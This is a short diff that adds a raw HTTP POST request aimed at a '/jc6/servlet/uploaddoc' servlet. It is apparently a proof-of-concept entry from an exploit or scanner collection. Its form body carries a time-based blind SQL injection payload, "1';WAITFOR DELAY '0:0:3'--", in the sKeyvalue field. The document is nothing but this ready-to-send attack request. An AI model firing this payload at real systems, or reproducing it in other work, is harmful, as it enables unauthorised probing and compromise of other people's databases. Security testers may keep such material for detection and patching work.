@@ -1,0 +1,10 @@
+POST /jc6/servlet/uploaddoc HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 50
+Content-Type: application/x-www-form-urlencoded
+User-Agent: Mozilla/5.0 (Windows NT 6.1; WOW64; rv:54.0) Gecko/20100101 Firefox/54.0
+
+key=readimage&sKeyvalue=1';WAITFOR DELAY '0:0:3'--
